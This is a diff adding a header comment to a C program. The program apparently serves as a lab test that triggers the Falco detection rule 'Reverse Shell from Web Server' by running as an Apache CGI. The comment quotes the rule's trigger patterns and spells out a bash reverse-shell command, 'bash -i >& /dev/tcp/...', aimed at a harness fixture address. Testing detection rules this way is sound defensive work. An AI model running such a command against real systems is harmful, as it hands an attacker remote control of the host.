@@ -1,5 +1,23 @@
-// Target rule: Reverse Shell from Web Server
-// Ruleset: Falco; exact rule name is the identifier in harness/manifest.json.
+/*
+ * TTP composite: web_reverse_shell
+ *
+ * Rule under test
+ *   Name:     Reverse Shell from Web Server
+ *   Ruleset:  Falco rules, commit e822409d (falco-sandbox_rules.yaml)
+ *   Fires on: A web-server process spawns a process whose command line matches
+ *             a reverse-shell pattern (such as containing "/dev/tcp/" or "bash
+ *             -i").
+ *
+ * Behavior
+ *   1. Execute /bin/bash -c "bash -i >& /dev/tcp/198.18.0.1/4446 0>&1".
+ *   2. Read /tmp/lab/received and confirm it holds SHELL_OK.
+ *
+ * Remarks
+ *   The program runs as an Apache CGI executable, so its parent is the web
+ *   server; relies on a harness fixture service at 198.18.0.1:4446 that
+ *   records the received bytes to /tmp/lab/received.
+ */
+
 #include "../internal/common.h"
 #include "../internal/utility.h"
 int main(int argc, char **argv) {
